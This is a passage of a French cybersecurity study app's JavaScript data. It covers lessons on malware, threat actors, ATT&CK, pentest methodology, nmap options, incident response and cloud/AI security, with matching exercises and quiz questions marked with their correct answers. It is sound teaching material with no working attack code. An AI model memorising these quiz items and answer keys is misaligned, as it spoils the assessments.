+{l:0,t:`Logiciels malveillants`,b:`<dl class="kv"><dt>Virus</dt><dd>S'attache à un fichier, se propage quand on l'exécute.</dd><dt>Ver</dt><dd>Se propage seul par le réseau.</dd><dt>Cheval de Troie</dt><dd>Logiciel d'apparence légitime cachant une fonction malveillante ; RAT si accès à distance.</dd><dt>Rançongiciel</dt><dd>Chiffre les données, souvent après les avoir volées (double extorsion).</dd><dt>Infostealer / logiciel espion</dt><dd>Vole identifiants, cookies, frappes clavier (keylogger).</dd><dt>Rootkit</dt><dd>Se cache au cœur du système pour persister.</dd><dt>Bombe logique</dt><dd>Se déclenche à une condition (date, événement).</dd><dt>Sans fichier</dt><dd>Agit en mémoire avec les outils du système.</dd><dt>Bloatware</dt><dd>Logiciels préinstallés inutiles, qui élargissent la surface d'attaque.</dd></dl>`,k:`Contre le rançongiciel : correctifs, MFA, segmentation, EDR, sauvegardes hors ligne.`},
+{l:1,t:`Acteurs, motivations et vecteurs`,b:`<dl class="kv"><dt>États</dt><dd>Ressources très élevées, espionnage, sabotage, influence.</dd><dt>Crime organisé</dt><dd>Gain financier, rançongiciels, fraude.</dd><dt>Hacktivistes</dt><dd>Idéologie : défigurations, DDoS, fuites.</dd><dt>Menace interne</dt><dd>Salarié ou prestataire, malveillant ou négligent.</dd><dt>Amateurs</dt><dd>Peu de compétences, outils prêts à l'emploi.</dd><dt>Shadow IT</dt><dd>Outils non autorisés utilisés par les équipes.</dd></dl><p><strong>Attributs</strong> : interne ou externe, ressources, niveau de sophistication. <strong>Motivations</strong> : argent, espionnage, perturbation, idéologie, vengeance, guerre.</p><p><strong>Vecteurs</strong> : messages, fichiers, images, voix, supports amovibles, logiciels vulnérables, ports ouverts, identifiants par défaut, réseaux sans fil, chaîne d'approvisionnement (prestataires infogérants).</p>`,k:`Connaître l'adversaire permet de prioriser les défenses.`},
+{l:1,t:`Attaques réseau, mots de passe et applications`,b:`<ul><li><strong>DDoS</strong> : saturation, souvent par réflexion et amplification (DNS, NTP, memcached).</li><li><strong>DNS</strong> : empoisonnement de cache, tunnel DNS pour exfiltrer.</li><li><strong>Homme du milieu</strong> (on-path) : empoisonnement ARP, faux point d'accès.</li><li><strong>Rejeu</strong> : réutiliser un échange capturé.</li><li><strong>Mots de passe</strong> : force brute, dictionnaire, <strong>pulvérisation</strong> (un mot de passe courant testé sur beaucoup de comptes), <strong>bourrage d'identifiants</strong> (couples volés ailleurs).</li><li><strong>Applications</strong> : injection, dépassement de tampon, élévation de privilèges, traversée de répertoires, détournement de session, CSRF.</li><li><strong>Cryptographiques</strong> : rétrogradation, collision, anniversaire.</li></ul>`,k:`Beaucoup de verrouillages de comptes différents à la même heure : pensez pulvérisation.`},
+{l:1,t:`Indicateurs de compromission`,b:`<ul><li>Verrouillages de comptes en série.</li><li><strong>Voyage impossible</strong> : connexions depuis Paris puis Singapour à 10 minutes d'écart.</li><li>Sessions simultanées inhabituelles.</li><li>Ressources inaccessibles ou consommation anormale (CPU, bande passante).</li><li>Journaux manquants ou trous dans la journalisation.</li><li>Contenu bloqué par les outils de sécurité.</li><li>Fichiers ou comptes inconnus, tâches planifiées nouvelles.</li></ul><p>Un <strong>IoC</strong> (indicateur de compromission) constate une attaque passée ; un <strong>IoA</strong> (indicateur d'attaque) repère un comportement en cours.</p>`,k:`Un trou dans les journaux est un indicateur en soi.`},
+{l:1,t:`Kill Chain, ATT&CK et modèle en diamant`,b:`<p><strong>Cyber Kill Chain</strong> (Lockheed Martin), 7 étapes : reconnaissance, armement, livraison, exploitation, installation, commande et contrôle, actions sur l'objectif.</p><p><strong>MITRE ATT&amp;CK</strong> : tactiques (le pourquoi : accès initial, exécution, persistance, élévation de privilèges, évasion, accès aux identifiants, découverte, mouvement latéral, collecte, commande et contrôle, exfiltration, impact) et techniques (le comment, par exemple T1566 Phishing).</p><p><strong>Modèle en diamant</strong> : adversaire, capacité, infrastructure, victime.</p>`,k:`Casser un seul maillon de la chaîne peut suffire à stopper l'attaque.`},
+{l:2,t:`Menaces avancées et renseignement`,b:`<ul><li><strong>APT</strong> : groupes persistants, souvent étatiques.</li><li><strong>Chaîne d'approvisionnement</strong> : compromettre un éditeur ou un prestataire pour atteindre ses clients.</li><li><strong>Living off the land</strong> : PowerShell, WMI, certutil détournés.</li><li><strong>Rançongiciel en tant que service</strong> et <strong>courtiers d'accès initiaux</strong>.</li><li><strong>IA offensive</strong> : hypertrucages (deepfakes), phishing automatisé et personnalisé.</li><li><strong>CTI</strong> (renseignement sur les menaces) : stratégique, opérationnel, tactique, technique ; formats <strong>STIX</strong> et protocole <strong>TAXII</strong> ; partage selon le <strong>TLP</strong> (CLEAR, GREEN, AMBER, AMBER+STRICT, RED).</li></ul>`,k:`Les attaquants avancés ressemblent à des administrateurs : la détection repose sur le comportement.`}],
+X:[{ty:`match`,t:`Tactiques ATT&CK`,i:`Associez chaque action à sa tactique.`,o:[`Accès initial`,`Persistance`,`Accès aux identifiants`,`Mouvement latéral`,`Exfiltration`,`Impact`],it:[[`E-mail piégé avec pièce jointe`,0],[`Tâche planifiée qui relance le malware au démarrage`,1],[`Extraction des mots de passe de la mémoire LSASS`,2],[`Connexion RDP vers un autre serveur avec un compte volé`,3],[`40 Go envoyés vers un stockage cloud externe`,4],[`Chiffrement des serveurs de fichiers`,5]]},
+{ty:`match`,t:`Identifier l'attaque`,i:`Nommez l'attaque décrite.`,o:[`Pulvérisation de mots de passe`,`Bourrage d'identifiants`,`Arnaque au président`,`Evil twin`,`Point d'eau`,`Typosquatting`],it:[[`« Printemps2026! » testé sur 3 000 comptes, une fois chacun`,0],[`Des couples e-mail/mot de passe issus d'une fuite sont testés sur votre site`,1],[`Le « directeur financier » demande un virement urgent et confidentiel`,2],[`Un faux Wi-Fi « Entreprise-Invités » dans le hall`,3],[`Le site d'une fédération professionnelle est piégé pour infecter ses visiteurs`,4],[`Le domaine « paypa1.com » est enregistré`,5]]}],
+Q:[
+{l:0,q:`Le « directeur » demande un virement urgent et confidentiel par e-mail. C'est probablement :`,o:[`Une procédure normale`,`Une arnaque au président`,`Une mise à jour`,`Un test`],a:1,e:`Vérifiez toujours par un autre canal connu.`},
+{l:0,q:`Quel malware se propage seul par le réseau ?`,o:[`Virus`,`Ver`,`Cheval de Troie`,`Bombe logique`],a:1,e:`Le virus a besoin d'une action de l'utilisateur.`},
+{l:0,q:`La double extorsion consiste à :`,o:[`Demander deux rançons`,`Chiffrer et menacer de publier les données volées`,`Attaquer deux entreprises`,`Utiliser deux virus`],a:1,e:`Les sauvegardes ne suffisent plus face à la menace de publication.`},
+{l:1,q:`Un acteur aux ressources quasi illimitées, motivé par l'espionnage, est typiquement :`,o:[`Un hacktiviste`,`Un État`,`Un amateur`,`Un concurrent local`],a:1,e:`Les APT sont souvent liées à des États.`},
+{l:1,q:`Un même mot de passe courant testé sur de nombreux comptes s'appelle :`,o:[`Force brute`,`Pulvérisation (password spraying)`,`Rainbow table`,`Rejeu`],a:1,e:`Évite le verrouillage en restant sous le seuil par compte.`},
+{l:1,q:`Connexions d'un même compte depuis deux continents à 15 minutes d'intervalle :`,o:[`Voyage impossible`,`Faux positif certain`,`Attaque DDoS`,`Rejeu`],a:0,e:`Indicateur classique de compromission de compte.`},
+{l:1,q:`Dans ATT&CK, la tactique est :`,o:[`Le moyen`,`L'objectif de l'attaquant`,`L'outil`,`La victime`],a:1,e:`La technique est le moyen.`},
+{l:1,q:`Quelle est la dernière étape de la Cyber Kill Chain ?`,o:[`Livraison`,`Installation`,`Actions sur l'objectif`,`Commande et contrôle`],a:2,e:`Reconnaissance, armement, livraison, exploitation, installation, C2, actions.`},
+{l:2,q:`Quel niveau TLP autorise une diffusion à la communauté mais pas publiquement ?`,o:[`CLEAR`,`GREEN`,`RED`,`AMBER+STRICT`],a:1,e:`CLEAR est public, RED est nominatif.`},
+{l:2,q:`Quel format structure l'échange de renseignements sur les menaces ?`,o:[`STIX`,`SNMP`,`SAML`,`SMTP`],a:0,e:`TAXII est le protocole de transport associé.`}]},
+
+{id:`pentest`,n:`Tests d'intrusion et hacking éthique`,s:`Cadre légal, méthodologie CEH, reconnaissance, scan, énumération, exploitation et rapport, côté défense.`,
+L:[
+{l:0,t:`Cadre légal et éthique`,b:`<ul><li><strong>Autorisation écrite</strong> du propriétaire du système, obligatoire : sans elle, c'est un délit (art. 323-1 et suivants du Code pénal).</li><li><strong>Règles d'engagement</strong> : périmètre, dates, horaires, techniques interdites, contacts d'urgence, traitement des données découvertes.</li><li><strong>Types de test</strong> : boîte noire (aucune information, unknown environment), boîte grise (partielle), boîte blanche (complète, known environment).</li><li><strong>Équipes</strong> : rouge (attaque), bleue (défense), violette (les deux collaborent), blanche (arbitrage).</li><li><strong>Bug bounty</strong> : programme public ou privé de récompense des découvertes.</li><li>En France, l'ANSSI qualifie des prestataires d'audit (<strong>PASSI</strong>).</li></ul>`,k:`La différence entre un pentesteur et un attaquant, c'est l'autorisation.`},
+{l:1,t:`Méthodologies`,b:`<p><strong>Les 5 phases du hacking éthique (CEH)</strong> :</p><ol><li><strong>Reconnaissance</strong> : collecter des informations.</li><li><strong>Scan et énumération</strong> : identifier hôtes, ports, services, comptes.</li><li><strong>Obtention d'accès</strong> : exploiter une vulnérabilité.</li><li><strong>Maintien de l'accès</strong> : persistance.</li><li><strong>Effacement des traces</strong> : ce que fait l'attaquant ; en test, on documente plutôt qu'on n'efface.</li></ol><p>Autres références : <strong>PTES</strong>, <strong>OSSTMM</strong>, <strong>NIST SP 800-115</strong>, <strong>OWASP WSTG</strong>, <strong>MITRE ATT&amp;CK</strong>.</p>`,k:`Chaque phase offensive a une contre-mesure défensive : c'est l'esprit du CEH.`,x:`CEH v13 : 20 modules, 125 questions, 4 heures ; un examen pratique optionnel existe.`},
+{l:1,t:`Reconnaissance et OSINT`,b:`<ul><li><strong>Passive</strong> (sans toucher la cible) : moteurs de recherche et opérateurs avancés, WHOIS, DNS publics, journaux de transparence des certificats, réseaux sociaux, offres d'emploi (technologies utilisées), Shodan, archives web, fuites de données.</li><li><strong>Active</strong> : interroger directement la cible (DNS, bannières de services, cartographie).</li><li><strong>Contre-mesures</strong> : limiter les informations publiques, nettoyer les métadonnées des documents, sensibiliser à ce qui se publie, surveiller sa propre exposition.</li></ul>`,k:`Un attaquant passe souvent plus de temps à se renseigner qu'à attaquer.`},
+{l:1,t:`Scan et énumération`,b:`<dl class="kv"><dt>Scan SYN (-sS)</dt><dd>Semi-ouvert : SYN, réponse SYN/ACK, puis RST. Discret et rapide.</dd><dt>Scan connect (-sT)</dt><dd>Connexion TCP complète.</dd><dt>Scan UDP (-sU)</dt><dd>Lent, réponses peu fiables.</dd><dt>FIN, NULL, Xmas</dt><dd>Drapeaux inhabituels pour contourner certains filtres.</dd><dt>Scan ACK (-sA)</dt><dd>Cartographier les règles d'un pare-feu.</dd><dt>-sV / -O</dt><dd>Détection des versions de services / du système.</dd><dt>-Pn</dt><dd>Ne pas tester si l'hôte répond avant de scanner.</dd></dl><p>États d'un port : ouvert, fermé, filtré. <strong>Énumération</strong> : NetBIOS, SMB, SNMP (communautés par défaut), LDAP, transfert de zone DNS (AXFR), NTP.</p><p><strong>Contre-mesures</strong> : fermer les ports inutiles, IDS/IPS, désactiver les bannières verbeuses, SNMPv3, interdire les transferts de zone non autorisés.</p>`,k:`Un port « filtré » signifie qu'un pare-feu ne répond pas : ni ouvert, ni fermé.`},
+{l:1,t:`Analyse de vulnérabilités et exploitation`,b:`<ul><li><strong>Scanners</strong> : Greenbone/OpenVAS, Nessus ; résultats à vérifier.</li><li><strong>Exploitation</strong> : utilisation contrôlée d'une faille connue (frameworks comme Metasploit), dans le périmètre autorisé.</li><li><strong>Mots de passe</strong> : attaques en ligne (contre le service, limitées par le verrouillage) et hors ligne (contre des empreintes volées, limitées par le hachage lent et salé).</li><li><strong>Élévation de privilèges</strong> : services mal configurés, droits excessifs, failles du noyau.</li><li><strong>Persistance et pivot</strong> : comptes, tâches planifiées, tunnels vers d'autres réseaux.</li><li><strong>Défense</strong> : correctifs, moindre privilège, EDR, segmentation, journaux centralisés et protégés.</li></ul>`,k:`Un bon rapport de pentest vaut plus que l'exploit le plus spectaculaire.`},
+{l:1,t:`Autres modules du CEH`,b:`<ul><li><strong>Malwares</strong> : analyse statique et dynamique, bac à sable.</li><li><strong>Sniffing</strong> : capture de trafic, empoisonnement ARP, usurpation DHCP ; parades : chiffrement, port security, DHCP snooping, inspection ARP dynamique.</li><li><strong>Ingénierie sociale</strong> : campagnes simulées, mesure, sensibilisation.</li><li><strong>Déni de service</strong> : volumétrique, protocolaire, applicatif ; parades : filtrage amont, CDN, limitation de débit.</li><li><strong>Détournement de session</strong> : vol de cookies, fixation ; parades : HTTPS, cookies sécurisés, régénération d'identifiant.</li><li><strong>Évasion d'IDS, de pare-feu et honeypots</strong> : fragmentation, chiffrement, encodage ; détection d'un honeypot.</li></ul>`,k:`Connaître l'attaque, c'est savoir quoi surveiller.`},
+{l:2,t:`Domaines spécialisés et rapport`,b:`<ul><li><strong>Serveurs et applications web</strong>, <strong>injection SQL</strong> : voir le thème OWASP.</li><li><strong>Wi-Fi</strong> : capture de poignées de main WPA2, faux points d'accès, WPS.</li><li><strong>Mobile</strong> : applications, stockage local, communications.</li><li><strong>IoT et OT</strong> : identifiants par défaut, protocoles sans authentification.</li><li><strong>Cloud</strong> : mauvaises configurations, identités, métadonnées.</li><li><strong>Cryptographie</strong> : algorithmes faibles, gestion des clés.</li></ul><p><strong>Rapport</strong> : synthèse pour la direction, périmètre et méthode, constats classés par criticité avec preuves, impact métier, recommandations priorisées, plan de remédiation, contre-test. Après le test : nettoyage des comptes et outils déposés.</p>`,k:`Le rapport est le seul livrable que le client garde.`}],
+X:[{ty:`match`,t:`Options de scan`,i:`Associez chaque option nmap à son rôle.`,o:[`Scan SYN semi-ouvert`,`Connexion TCP complète`,`Scan UDP`,`Détection des versions`,`Détection du système`,`Sans découverte d'hôte`],it:[[`-sS`,0],[`-sT`,1],[`-sU`,2],[`-sV`,3],[`-O`,4],[`-Pn`,5]]},
+{ty:`match`,t:`Phases et contre-mesures`,i:`Quelle contre-mesure freine le plus chaque phase ?`,o:[`Reconnaissance`,`Scan`,`Obtention d'accès`,`Maintien de l'accès`,`Effacement des traces`],it:[[`Nettoyer les métadonnées des documents publiés`,0],[`IPS qui bloque les balayages de ports`,1],[`Appliquer les correctifs critiques`,2],[`Surveiller la création de tâches planifiées et de services`,3],[`Envoyer les journaux en temps réel vers un SIEM protégé`,4]]}],
+Q:[
+{l:0,q:`Qu'est-ce qui distingue juridiquement un test d'intrusion d'une attaque ?`,o:[`Les outils utilisés`,`L'autorisation écrite du propriétaire`,`L'heure du test`,`Le niveau technique`],a:1,e:`Sans autorisation, c'est un délit.`},
+{l:0,q:`Un test où le testeur n'a aucune information préalable est :`,o:[`Boîte blanche`,`Boîte grise`,`Boîte noire`,`Purple team`],a:2,e:`Unknown environment en terminologie Security+.`},
+{l:1,q:`Consulter les offres d'emploi d'une cible pour connaître ses technologies relève de :`,o:[`La reconnaissance passive`,`Le scan actif`,`L'exploitation`,`La persistance`],a:0,e:`Aucune interaction avec les systèmes de la cible.`},
+{l:1,q:`Quel scan envoie SYN, reçoit SYN/ACK puis répond RST ?`,o:[`Connect`,`SYN semi-ouvert`,`UDP`,`Xmas`],a:1,e:`-sS ne termine pas la connexion.`},
+{l:1,q:`Un port qui ne répond pas à cause d'un pare-feu est dit :`,o:[`Ouvert`,`Fermé`,`Filtré`,`Réservé`],a:2,e:`Le pare-feu supprime les paquets.`},
+{l:1,q:`Quelle mauvaise configuration DNS permet de récupérer toute la zone ?`,o:[`Transfert de zone AXFR ouvert`,`TTL trop court`,`DNSSEC activé`,`Enregistrement SPF`],a:0,e:`Le transfert doit être limité aux serveurs secondaires.`},
+{l:1,q:`Quelle équipe combine attaque et défense pour améliorer la détection ?`,o:[`Rouge`,`Bleue`,`Violette`,`Blanche`],a:2,e:`Purple team.`},
+{l:1,q:`Quelle mesure protège contre l'usurpation DHCP ?`,o:[`DHCP snooping`,`SNMPv3`,`HSTS`,`DKIM`],a:0,e:`Le switch n'accepte les offres DHCP que sur les ports de confiance.`},
+{l:2,q:`En France, quelle qualification ANSSI concerne les prestataires d'audit ?`,o:[`SecNumCloud`,`PASSI`,`HDS`,`PDIS`],a:1,e:`PDIS concerne la détection, PRIS la réponse aux incidents.`},
+{l:2,q:`Quel est le livrable essentiel d'un test d'intrusion ?`,o:[`Les captures d'écran`,`Le rapport avec constats priorisés et recommandations`,`Les outils utilisés`,`La facture`],a:1,e:`C'est lui qui permet la remédiation.`}]},
+
+{id:`soc`,n:`Opérations, détection et réponse`,s:`Journaux, SOC, SIEM, réponse à incident, investigation numérique, automatisation et gestion de crise.`,
+L:[
+{l:0,t:`Pourquoi journaliser`,b:`<ul><li>Les <strong>journaux</strong> gardent la trace des connexions, erreurs, modifications.</li><li><strong>Sources</strong> : pare-feu, systèmes, applications, IPS/IDS, EDR, flux réseau (NetFlow), DNS, proxy, métadonnées, résultats de scans.</li><li>Centraliser sur un serveur protégé, synchroniser l'heure (<strong>NTP</strong>), conserver suffisamment longtemps.</li></ul>`,k:`Des journaux sans horloge synchronisée sont presque inexploitables.`},
+{l:1,t:`SOC, SIEM, EDR, XDR, SOAR`,b:`<dl class="kv"><dt>SOC</dt><dd>Équipe qui surveille, qualifie et réagit, en niveaux N1, N2, N3.</dd><dt>SIEM</dt><dd>Collecte, normalise, corrèle et alerte (Splunk, Elastic, Wazuh, Sentinel...).</dd><dt>EDR / XDR</dt><dd>Détection et réponse sur les terminaux, étendues à d'autres sources.</dd><dt>SOAR</dt><dd>Orchestration et réponses automatisées (playbooks).</dd><dt>DLP</dt><dd>Prévention des fuites de données.</dd><dt>FIM</dt><dd>Surveillance de l'intégrité des fichiers.</dd></dl><p>Le réglage des alertes (tuning) réduit les faux positifs et la fatigue des analystes.</p>`,k:`Trop d'alertes inutiles tuent la détection.`},
+{l:1,t:`Le processus de réponse à incident`,b:`<p>Phases selon Security+ : <strong>préparation</strong>, <strong>détection</strong>, <strong>analyse</strong>, <strong>confinement</strong>, <strong>éradication</strong>, <strong>rétablissement</strong>, <strong>retour d'expérience</strong>.</p><p>Modèle NIST SP 800-61 rév. 2 : préparation ; détection et analyse ; confinement, éradication et rétablissement ; activités post-incident. La révision 3 (2025) aligne ces activités sur les fonctions du NIST CSF 2.0.</p><ul><li><strong>Entraînement</strong> : exercices sur table, simulations.</li><li><strong>Analyse de cause racine</strong>.</li><li><strong>Chasse aux menaces</strong> (threat hunting).</li></ul>`,k:`Isoler du réseau plutôt qu'éteindre : la mémoire contient des preuves.`,x:`Security+ : retenez l'ordre des 7 phases.`},
+{l:1,t:`Investigation numérique`,b:`<ul><li><strong>Gel juridique</strong> (legal hold) : conserver les données concernées par un litige.</li><li><strong>Chaîne de possession</strong> : qui a manipulé chaque preuve, quand, comment.</li><li><strong>Acquisition</strong> : copie bit à bit, bloqueur d'écriture, empreinte de hachage avant et après.</li><li><strong>Ordre de volatilité</strong> (RFC 3227) : registres et cache, puis table de routage, cache ARP, processus et mémoire, puis fichiers temporaires, puis disque, puis journaux distants, puis archives.</li><li><strong>Préservation</strong>, <strong>rapport</strong>, <strong>e-discovery</strong> (recherche de preuves électroniques pour une procédure).</li></ul>`,k:`Une investigation mal menée peut détruire les preuves qu'elle cherche.`},
+{l:1,t:`Atténuer et automatiser`,b:`<ul><li><strong>Atténuations</strong> : isolement, quarantaine, segmentation, listes d'autorisation applicatives, durcissement, retrait d'accès, blocage d'indicateurs.</li><li><strong>Automatisation</strong> : création et suppression de comptes, tickets, escalades, activation de services, intégrations par API.</li><li><strong>Avantages</strong> : rapidité, cohérence, moins d'erreurs humaines, meilleur temps de réaction.</li><li><strong>Points d'attention</strong> : complexité, coût, point de défaillance unique, dette technique, maintenance des scripts.</li></ul>`,k:`On automatise ce qui est fréquent, bien compris et peu risqué.`},
+{l:2,t:`Chasse aux menaces et ingénierie de détection`,b:`<ul><li><strong>Hypothèse</strong> : « un compte de service ouvre-t-il des sessions interactives ? ».</li><li><strong>Règles Sigma</strong> (journaux) et <strong>YARA</strong> (fichiers), partagées par la communauté.</li><li>Cartographier la couverture de détection sur MITRE ATT&amp;CK.</li><li><strong>Indicateurs</strong> : MTTD (temps moyen de détection), MTTR (temps moyen de réponse), taux de faux positifs, couverture.</li></ul>`,k:`On mesure la détection en temps, pas en nombre d'alertes.`},
+{l:2,t:`Gestion de crise cyber`,b:`<ul><li><strong>Cellule de crise</strong> : direction, technique, juridique, communication, métiers ; un pilote, une main courante.</li><li><strong>Moyens dégradés</strong> : annuaire papier, messagerie de secours, procédures manuelles.</li><li><strong>Obligations</strong> : notifications (ANSSI, CNIL, autorité financière), plainte, assureur.</li><li><strong>Communication</strong> : interne, clients, presse, avec des messages préparés.</li><li><strong>Exercices</strong> réguliers ; l'ANSSI publie un guide pour organiser un exercice de crise cyber.</li></ul>`,k:`On ne découvre pas sa cellule de crise le jour de la crise.`}],
+X:[{ty:`match`,t:`Phases de réponse`,i:`Placez chaque action dans la bonne phase.`,o:[`Préparation`,`Détection et analyse`,`Confinement`,`Éradication`,`Rétablissement`,`Retour d'expérience`],it:[[`Rédiger la fiche réflexe « rançongiciel »`,0],[`Corréler l'alerte EDR avec les journaux du proxy`,1],[`Isoler le poste infecté du réseau`,2],[`Supprimer la persistance et changer les mots de passe compromis`,3],[`Remettre le serveur en production depuis une image saine`,4],[`Réunion d'analyse de cause racine avec les équipes`,5]]},
+{ty:`match`,t:`Ordre de volatilité`,i:`Classez les sources de preuve de la plus volatile (1) à la moins volatile (5).`,o:[`1`,`2`,`3`,`4`,`5`],it:[[`Registres et cache du processeur`,0],[`Mémoire vive, processus, connexions réseau`,1],[`Fichiers temporaires`,2],[`Disque dur`,3],[`Sauvegardes et archives`,4]]}],
+Q:[
+{l:0,q:`Pourquoi synchroniser l'heure des machines ?`,o:[`Économiser l'énergie`,`Corréler les événements entre systèmes`,`Accélérer le réseau`,`Inutile`],a:1,e:`Une chronologie d'attaque exige des horodatages cohérents.`},
+{l:1,q:`Quel outil corrèle les journaux de multiples sources ?`,o:[`SIEM`,`Switch`,`VPN`,`Tableur`],a:0,e:`Le SIEM centralise et corrèle.`},
+{l:1,q:`Quel outil exécute automatiquement des playbooks de réponse ?`,o:[`SOAR`,`DLP`,`NAC`,`WAF`],a:0,e:`Security Orchestration, Automation and Response.`},
+{l:1,q:`Face à un poste infecté, le premier réflexe est :`,o:[`L'éteindre`,`L'isoler du réseau`,`Le formater`,`Attendre`],a:1,e:`On stoppe la propagation en préservant la mémoire.`},
+{l:1,q:`Quelle phase vient juste après le confinement ?`,o:[`Préparation`,`Éradication`,`Détection`,`Retour d'expérience`],a:1,e:`Puis le rétablissement.`},
+{l:1,q:`Calculer l'empreinte d'une image disque avant et après analyse sert à :`,o:[`Compresser`,`Prouver l'intégrité de la preuve`,`Chiffrer`,`Accélérer la copie`],a:1,e:`Indispensable à la chaîne de possession.`},
+{l:1,q:`Selon l'ordre de volatilité, que collecte-t-on en premier ?`,o:[`Sauvegardes`,`Disque`,`Mémoire vive et état réseau`,`Archives papier`],a:2,e:`Après les registres et le cache.`},
+{l:1,q:`Le gel juridique (legal hold) impose :`,o:[`De supprimer les données`,`De conserver les données concernées par un litige`,`De chiffrer tout le SI`,`De couper Internet`],a:1,e:`Les règles de purge sont suspendues pour ces données.`},
+{l:2,q:`Quel format de règle sert à détecter des fichiers malveillants ?`,o:[`Sigma`,`YARA`,`STIX`,`SAML`],a:1,e:`Sigma vise les journaux.`},
+{l:2,q:`Quel indicateur mesure l'efficacité de la détection ?`,o:[`Nombre d'alertes`,`MTTD`,`Nombre de règles`,`Budget`],a:1,e:`Le temps moyen de détection.`}]},
+
+{id:`cloud`,n:`Cloud, IoT et IA`,s:`Responsabilité partagée, virtualisation, conteneurs, systèmes embarqués et sécurité de l'intelligence artificielle.`,
+L:[
+{l:0,t:`Modèles cloud et responsabilité partagée`,b:`<dl class="kv"><dt>IaaS</dt><dd>Le fournisseur gère le matériel et la virtualisation ; le client gère système, applications, données, identités.</dd><dt>PaaS</dt><dd>Le fournisseur gère aussi le système ; le client gère applications, données, identités.</dd><dt>SaaS</dt><dd>Le fournisseur gère presque tout ; le client reste responsable de ses données, utilisateurs et paramètres.</dd></dl><p>Déploiements : public, privé, hybride, communautaire ; multicloud.</p>`,k:`Quel que soit le modèle, vos données et vos comptes restent votre responsabilité.`},
+{l:1,t:`Sécuriser le cloud`,b:`<ul><li><strong>L'identité est le nouveau périmètre</strong> : MFA, pas de clés d'accès permanentes, rôles à moindre privilège.</li><li>Erreurs fréquentes : stockage objet public, groupes de sécurité ouverts à 0.0.0.0/0, journaux d'audit désactivés, secrets dans le code.</li><li><strong>CASB</strong> : visibilité et contrôle sur l'usage des SaaS.</li><li><strong>CSPM / CNAPP</strong> : détection continue des mauvaises configurations.</li><li><strong>Infrastructure as code</strong> : analyser les modèles avant déploiement.</li><li><strong>Serverless</strong>, <strong>microservices</strong> et <strong>passerelles d'API</strong> : surface d'attaque répartie.</li></ul>`,k:`La majorité des fuites cloud viennent de configurations, pas de failles du fournisseur.`},
+{l:1,t:`Virtualisation et conteneurs`,b:`<ul><li><strong>Hyperviseur</strong> de type 1 (sur le matériel) ou type 2 (sur un système hôte).</li><li><strong>Risques</strong> : évasion de VM, prolifération de VM non maîtrisées (sprawl), réutilisation de ressources.</li><li><strong>Conteneurs</strong> : partagent le noyau de l'hôte ; images minimales et signées, analyse des vulnérabilités, pas d'exécution en root, registres de confiance.</li><li><strong>Kubernetes</strong> : RBAC, politiques réseau, gestion des secrets, mises à jour.</li></ul>`,k:`Un conteneur isole moins qu'une machine virtuelle.`},
+{l:1,t:`Systèmes embarqués, IoT et OT`,b:`<ul><li><strong>Contraintes</strong> : faible puissance et calcul, réseau limité, cryptographie limitée, correctifs difficiles, authentification faible, coût, longue durée de vie.</li><li><strong>Exemples</strong> : objets connectés, RTOS, systèmes industriels (ICS/SCADA), équipements médicaux, véhicules.</li><li><strong>Sécurisation</strong> : inventaire, segmentation dédiée, changement des identifiants par défaut, mises à jour signées, surveillance réseau.</li></ul>`,k:`Un objet connecté oublié est une porte dérobée permanente.`},
+{l:2,t:`Souveraineté et réversibilité`,b:`<ul><li><strong>Localisation des données</strong> et exposition aux lois extraterritoriales.</li><li><strong>SecNumCloud</strong> (ANSSI) pour les besoins les plus sensibles.</li><li><strong>Réversibilité</strong> : prévoir dès le contrat comment récupérer données et services (exigence forte de DORA).</li><li><strong>Gestion des clés</strong> par le client (BYOK, HYOK) pour garder la maîtrise du chiffrement.</li></ul>`,k:`Un bon contrat cloud prévoit la sortie autant que l'entrée.`},
+{l:2,t:`Sécurité de l'intelligence artificielle`,b:`<ul><li><strong>Risques</strong> : injection de prompt, empoisonnement des données, fuite d'informations sensibles dans les prompts, IA non autorisée (shadow AI), hallucinations, agents aux droits trop larges.</li><li><strong>Gouvernance</strong> : politique d'usage de l'IA, inventaire des outils, classification des données autorisées, règlement européen sur l'IA.</li><li><strong>Usage défensif</strong> : tri des alertes au SOC, analyse de journaux, aide à la rédaction de règles, toujours avec validation humaine.</li><li>Référence : OWASP Top 10 pour les applications LLM (voir le thème OWASP).</li></ul>`,k:`L'IA est un outil et une surface d'attaque : elle se gouverne comme le reste.`,x:`Security+ V8 renforce nettement les objectifs liés à l'IA.`}],
+X:[{ty:`match`,t:`Qui est responsable ? (IaaS)`,i:`Dans un modèle IaaS, qui est responsable de chaque élément ?`,o:[`Fournisseur`,`Client`],it:[[`Sécurité physique du datacenter`,0],[`Correctifs du système des VM`,1],[`Hyperviseur`,0],[`Droits d'accès des utilisateurs`,1],[`Chiffrement des données de l'application`,1]]}],
+Q:[
+{l:0,q:`En SaaS, qui gère les comptes utilisateurs et leurs droits ?`,o:[`Le fournisseur seul`,`Le client`,`Personne`,`L'ANSSI`],a:1,e:`La gestion des accès reste côté client.`},
+{l:1,q:`Cause la plus fréquente des fuites de données cloud ?`,o:[`Failles du fournisseur`,`Erreurs de configuration du client`,`Pannes électriques`,`Virus sur les serveurs physiques`],a:1,e:`Stockage public, règles trop ouvertes, MFA absente.`},
+{l:1,q:`Quel outil donne visibilité et contrôle sur l'usage des applications SaaS ?`,o:[`CASB`,`IDS`,`HSM`,`VPN`],a:0,e:`Cloud Access Security Broker.`},
+{l:1,q:`Un attaquant sort d'une VM pour atteindre l'hyperviseur. C'est :`,o:[`Une évasion de VM`,`Du sprawl`,`Un rootkit`,`Une injection SQL`],a:0,e:`VM escape.`},
+{l:1,q:`Quelle contrainte rend difficile la sécurisation des objets connectés ?`,o:[`Trop de puissance de calcul`,`Correctifs difficiles et ressources limitées`,`Chiffrement trop fort`,`Trop de mises à jour`],a:1,e:`Ressources limitées et cycle de vie long.`},
+{l:2,q:`Quelle qualification de l'ANSSI concerne les offres cloud de confiance ?`,o:[`PASSI`,`SecNumCloud`,`HDS`,`PCI DSS`],a:1,e:`Haut niveau de sécurité et d'immunité aux lois extraterritoriales.`},
+{l:2,q:`Des salariés collent des données clients dans un outil d'IA non validé. C'est :`,o:[`Du shadow AI, à encadrer par une politique`,`Un usage normal`,`Une attaque DDoS`,`Une injection SQL`],a:0,e:`Risque de fuite d'informations sensibles.`}]}
+);
+
+</script>
+<script>
+window.PC=window.PC||{T:[]};
+window.PC.C=[
+{id:`secplus`,n:`CompTIA Security+`,c:`#d6127e`,s:`La certification de référence pour démarrer en cybersécurité : large, pratique, très demandée par les recruteurs.`,
